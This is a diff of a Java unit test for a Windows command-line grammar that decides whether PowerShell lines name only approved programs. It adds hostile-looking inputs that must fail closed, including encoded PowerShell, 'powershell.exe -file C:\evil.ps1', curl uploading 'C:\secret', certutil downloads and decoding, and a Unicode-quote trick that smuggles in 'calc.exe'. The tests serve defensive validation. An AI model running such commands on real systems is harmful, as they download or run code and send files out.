@@ -104,7 +104,7 @@ class WindowsCommandLineGrammarTest {
     }
 
     @Test
-    @DisplayName("grammar contract: the grammar states the operating system whose shell it reads (RC-B-623 platform windows)")
+    @DisplayName("grammar contract: the grammar states the operating system whose shell it reads (platform windows)")
     void thePlatformIsStated() {
         assertThat(grammar.platform().wire()).isEqualTo("windows");
     }
@@ -112,7 +112,7 @@ class WindowsCommandLineGrammarTest {
     // ---- 2.x cases ----
 
     @Test
-    @DisplayName("RC-B-566: a static whole-line name is recognised and its case is normalised (6 inputs of windows-command-line.test.mjs:245)")
+    @DisplayName("a static whole-line name is recognised and its case is normalised (6 inputs of windows-command-line.test.mjs:245)")
     void staticNamesAreRecognisedAndCaseFolded() {
         List<Reads> cases = List.of(
             reads("WHOAMI.EXE /user", "whoami.exe"),
@@ -126,7 +126,7 @@ class WindowsCommandLineGrammarTest {
     }
 
     @Test
-    @DisplayName("RC-B-566: windowsPolicyName gives the comparison key of a path and of a module-qualified name")
+    @DisplayName("windowsPolicyName gives the comparison key of a path and of a module-qualified name")
     void policyNamesAreNormalised() {
         assertThat(grammar.normalize("C:/Program Files/Tool.EXE")).isInstanceOfSatisfying(NormalizedName.Accepted.class,
             accepted -> assertThat(accepted.name().key()).isEqualTo("c:\\program files\\tool.exe"));
@@ -135,7 +135,7 @@ class WindowsCommandLineGrammarTest {
     }
 
     @Test
-    @DisplayName("RC-B-566: the order of the names is the order they are found in and a repeated name (any case) is listed once")
+    @DisplayName("the order of the names is the order they are found in and a repeated name (any case) is listed once")
     void namesKeepInsertionOrderWithoutDuplicates() {
         assertReadsCompletely(List.of(
             reads("whoami.exe; hostname.exe; whoami.exe", "whoami.exe", "hostname.exe"),
@@ -149,7 +149,7 @@ class WindowsCommandLineGrammarTest {
     }
 
     @Test
-    @DisplayName("RC-B-566: PowerShell never uses sudo, and a line that names sudo is not a name of this grammar")
+    @DisplayName("PowerShell never uses sudo, and a line that names sudo is not a name of this grammar")
     void sudoIsNeverUsed() {
         CommandLineAnalysis analysis = analyze("sudo -n whoami.exe");
         assertThat(analysis.isComplete()).isFalse();
@@ -158,7 +158,7 @@ class WindowsCommandLineGrammarTest {
     }
 
     @Test
-    @DisplayName("RC-B-567: an incomplete or risky construct gives up the name approval (21 inputs of windows-command-line.test.mjs:245)")
+    @DisplayName("an incomplete or risky construct gives up the name approval (21 inputs of windows-command-line.test.mjs:245)")
     void incompleteOrRiskyConstructsAreIncomplete() {
         List<String> lines = List.of("ls", "Get-Date", "customFunction arg", "$name arg", "& $name", "& {whoami.exe}", "whoami.exe \"$env:USER\"", "whoami.exe $(hostname.exe)",
             "whoami.exe `x", "whoami.exe > out.txt", "whoami.exe --% %USER%", "whoami.exe |", "whoami.exe || hostname.exe", "whoami.exe && hostname.exe", "'C:\\tool.exe'",
@@ -168,7 +168,7 @@ class WindowsCommandLineGrammarTest {
     }
 
     @Test
-    @DisplayName("RC-B-567: more incomplete shapes: a dangling or doubled separator, an unclosed quote, a bare call operator, a TAB (a control character)")
+    @DisplayName("more incomplete shapes: a dangling or doubled separator, an unclosed quote, a bare call operator, a TAB (a control character)")
     void moreIncompleteShapes() {
         assertIncomplete(List.of("; whoami.exe", "whoami.exe;;", "whoami.exe ; | hostname.exe", "whoami.exe '", "whoami.exe \"abc", "&", "& ", "whoami.exe\t/all",
             "whoami.exe 'a'b", "whoami.exe (1)", "whoami.exe {x}", "whoami.exe [x]", "whoami.exe a,b", "whoami.exe a~b", "whoami.exe a&b"));
@@ -178,7 +178,7 @@ class WindowsCommandLineGrammarTest {
     }
 
     @Test
-    @DisplayName("RC-B-567: text that is not a policy name is refused as an answer (the non-null names of windows-command-line.test.mjs:245)")
+    @DisplayName("text that is not a policy name is refused as an answer (the non-null names of windows-command-line.test.mjs:245)")
     void invalidPolicyNamesAreRefused() {
         for (String name : List.of("Get-Date", " git.exe", "git.exe ", "C:\\a:stream.exe", "C:\\" + "가".repeat(171) + ".exe")) {
             assertThat(grammar.normalize(name)).as(name).isInstanceOf(NormalizedName.Rejected.class);
@@ -186,7 +186,7 @@ class WindowsCommandLineGrammarTest {
     }
 
     @Test
-    @DisplayName("RC-B-569 S-D0070: a PowerShell Unicode quote anywhere gives up the whole name approval: no name, incomplete, no sudo (7 shapes x 7 quotes)")
+    @DisplayName("a PowerShell Unicode quote anywhere gives up the whole name approval: no name, incomplete, no sudo (7 shapes x 7 quotes)")
     void curvedQuotesGiveUpEverything() {
         CommandLineAnalysis attack = analyze("whoami.exe 'ok\u2019; calc.exe; #'");
         assertThat(attack).isEqualTo(NOTHING_KNOWN);
@@ -204,7 +204,7 @@ class WindowsCommandLineGrammarTest {
     }
 
     @Test
-    @DisplayName("RC-B-569 S-D0070: a name with a PowerShell Unicode quote is refused as a policy name (3 shapes x 7 quotes)")
+    @DisplayName("a name with a PowerShell Unicode quote is refused as a policy name (3 shapes x 7 quotes)")
     void policyNamesWithCurvedQuotesAreRefused() {
         for (String quote : List.of("\u2018", "\u2019", "\u201a", "\u201b", "\u201c", "\u201d", "\u201e")) {
             for (String name : List.of("whoami" + quote + ".exe", "C:/dir" + quote + "/tool.exe", "C:/dir/tool" + quote + ".exe")) {
@@ -214,7 +214,7 @@ class WindowsCommandLineGrammarTest {
     }
 
     @Test
-    @DisplayName("RC-B-569: a line with plain quotes is still read: two names")
+    @DisplayName("a line with plain quotes is still read: two names")
     void plainQuotesAreStillRead() {
         CommandLineAnalysis analysis = analyze("whoami.exe 'ok'; hostname.exe");
         assertThat(analysis.isComplete()).isTrue();
@@ -223,7 +223,7 @@ class WindowsCommandLineGrammarTest {
     }
 
     @Test
-    @DisplayName("RC-B-075: a multiline command never gives a partial name approval (3 PowerShell programs and 3 more lines of multiline-commands.test.mjs:105)")
+    @DisplayName("a multiline command never gives a partial name approval (3 PowerShell programs and 3 more lines of multiline-commands.test.mjs:105)")
     void multilineCommandsAreIncomplete() {
         List<String> lines = List.of(
             "$value = @'\n한글 $env:PATH 'literal'\n'@\n[Console]::Write($value)",
@@ -240,7 +240,7 @@ class WindowsCommandLineGrammarTest {
     }
 
     @Test
-    @DisplayName("SSH_PORTAL-D-0072: dangerous PowerShell cmdlets, shell exec flags, and file-writing tool flags fail closed as INCOMPLETE")
+    @DisplayName("dangerous PowerShell cmdlets, shell exec flags, and file-writing tool flags fail closed as INCOMPLETE")
     void dangerousCmdletsAndFlagsAreIncomplete() {
         List<String> unsafeLines = List.of(
             "Microsoft.PowerShell.Utility\\Invoke-Expression 'whoami.exe'",
@@ -255,6 +255,7 @@ class WindowsCommandLineGrammarTest {
             "powershell.exe -EncodedCommand ZQBjAGgAbwA=",
             "powershell.exe -Encoded ZQBjAGgAbwA=",
             "powershell.exe -Enc ZQBjAGgAbwA=",
+            "powershell.exe -file C:\\evil.ps1",
             "powershell.exe whoami.exe",
             "powershell.exe -NoProfile whoami.exe",
             "pwsh.exe -enc ZQBjAGgAbwA=",
@@ -269,14 +270,23 @@ class WindowsCommandLineGrammarTest {
             "git.exe diff --output=C:\\temp\\out.txt",
             "git.exe diff -o C:\\temp\\out.txt",
             "git.exe -c core.sshCommand=calc.exe status",
+            "git.exe -C C:\\repo status",
+            "git.exe config user.name evil",
             "git.exe diff --ext-diff",
             "curl.exe -o C:\\temp\\out.bin https://example.com",
             "curl.exe --output C:\\temp\\out.bin https://example.com",
+            "curl.exe -sO https://example.com",
+            "curl.exe -so C:\\out https://example.com",
+            "curl.exe -sT C:\\secret https://example.com",
+            "curl.exe -sK evil.cfg https://example.com",
+            "curl.exe -4o C:\\out https://example.com",
             "curl.exe -d secret https://example.com",
             "tar.exe -xf a.tar --to-command=cmd.exe",
             "sort.exe -o C:\\temp\\sorted.txt C:\\temp\\in.txt",
             "certutil.exe -urlcache -f https://example.com/a.bin C:\\temp\\a.bin",
             "certutil.exe -decode in.b64 out.bin",
+            "certutil.exe /decodehex in.hex out.bin",
+            "certutil.exe /f -decode in out",
             "Microsoft.PowerShell.Utility\\Invoke-WebRequest https://example.com \u2013OutFile C:\\temp\\x.txt",
             "Microsoft.PowerShell.Utility\\Invoke-WebRequest https://example.com \u2014OutFile C:\\temp\\x.txt",
             "Microsoft.PowerShell.Utility\\Invoke-WebRequest https://example.com \u2015OutFile C:\\temp\\x.txt",
@@ -286,7 +296,9 @@ class WindowsCommandLineGrammarTest {
             "curl.exe --stderr C:\\temp\\err.txt https://example.com",
             "tar.exe --to-comm=cmd.exe -xf a.tar",
             "sort.exe --compress-prog=cmd.exe C:\\temp\\in.txt");
-        assertIncomplete(unsafeLines);
+        for (String line : unsafeLines) {
+            assertThat(analyze(line).completeness()).as(line).isEqualTo(Completeness.INCOMPLETE);
+        }
 
         // Safe read-only invocations remain COMPLETE.
         assertReadsCompletely(List.of(
